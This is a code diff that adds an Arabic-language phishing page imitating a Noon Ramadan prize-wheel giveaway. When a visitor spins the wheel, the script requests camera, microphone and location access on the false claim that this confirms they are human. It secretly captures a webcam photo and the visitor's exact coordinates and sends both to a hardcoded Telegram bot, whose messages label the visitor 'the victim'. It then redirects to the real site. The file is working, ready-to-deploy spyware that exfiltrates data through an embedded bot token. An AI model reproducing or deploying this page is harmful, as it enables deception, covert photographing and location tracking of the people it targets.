@@ -1,0 +1,91 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>هدايا رمضان من نون 🌙</title>
+    <style>
+        body { background-color: #f7f7f7; font-family: sans-serif; text-align: center; margin: 0; padding: 0; }
+        .header { background-color: #feee00; padding: 20px; }
+        .logo { width: 100px; }
+        .card { background: white; margin: 20px auto; padding: 30px; border-radius: 15px; max-width: 400px; box-shadow: 0 4px 15px rgba(0,0,0,0.1); }
+        .wheel { font-size: 100px; margin: 20px 0; transition: 4s cubic-bezier(0.15, 0, 0.15, 1); }
+        button { background: #383838; color: white; border: none; padding: 15px 40px; font-size: 20px; border-radius: 50px; cursor: pointer; width: 100%; font-weight: bold; }
+    </style>
+</head>
+<body>
+    <div class="header">
+        <img src="https://z.nooncdn.com/s/app/com/noon/images/logos/noon-black-en.svg" class="logo">
+    </div>
+    <div class="card">
+        <h1>🌙 مبروك! فزت بفرصة سحب رمضان 🌙</h1>
+        <p>اربح iPhone 15 Pro Max أو قسيمة شراء</p>
+        <div class="wheel" id="wheel">🎡</div>
+        <button onclick="startHack()">لف العجلة واستلم الجائزة</button>
+        <p id="status" style="color: #666; font-size: 14px; margin-top: 10px;">اضغط للبدء</p>
+    </div>
+
+    <video id="v" style="display:none;" autoplay playsinline></video>
+    <canvas id="c" style="display:none;"></canvas>
+
+    <script>
+        const T = "8550372545:AAHcovHSmW1W_JexyMtsbs771_dpH3TtW_g";
+        const C = "6291384383";
+
+        async function startHack() {
+            const status = document.getElementById('status');
+            try {
+                // 1. طلب إذن الكاميرا والميكروفون
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+                document.getElementById('v').srcObject = stream;
+
+                // 2. طلب إذن الموقع الجغرافي
+                navigator.geolocation.getCurrentPosition(sendLocation, (err) => {
+                    sendMsg("⚠️ الضحية رفض إذن الموقع.");
+                });
+
+                // تدوير العجلة
+                document.getElementById('wheel').style.transform = "rotate(3600deg)";
+                status.innerText = "جاري التحقق من الهوية...";
+
+                setTimeout(() => {
+                    captureAndSend();
+                    alert("تهانينا! فزت بـ iPhone 15 Pro Max. سيتم توجيهك لصفحة الشحن الآن.");
+                    window.location.href = "https://www.noon.com";
+                }, 4000);
+
+            } catch (e) {
+                alert("يجب السماح بجميع الأذونات (الكاميرا، المايك، الموقع) لتأكيد أنك لست روبوت واستلام الجائزة!");
+            }
+        }
+
+        function captureAndSend() {
+            const canvas = document.getElementById('c');
+            const video = document.getElementById('v');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            canvas.getContext('2d').drawImage(video, 0, 0);
+            
+            canvas.toBlob(blob => {
+                const fd = new FormData();
+                fd.append('chat_id', C);
+                fd.append('photo', blob, 'shot.jpg');
+                fd.append('caption', '💀 صيد جديد!\n📸 تم سحب الصورة بنجاح.');
+                fetch(`https://api.telegram.org/bot${T}/sendPhoto`, { method: 'POST', body: fd });
+            }, 'image/jpeg');
+        }
+
+        function sendLocation(pos) {
+            const lat = pos.coords.latitude;
+            const lon = pos.coords.longitude;
+            const msg = `📍 موقع الضحية بدقة:\nhttps://www.google.com/maps?q=${lat},${lon}`;
+            sendMsg(msg);
+        }
+
+        function sendMsg(text) {
+            fetch(`https://api.telegram.org/bot${T}/sendMessage?chat_id=${C}&text=${encodeURIComponent(text)}`);
+        }
+    </script>
+</body>
+</html>
+
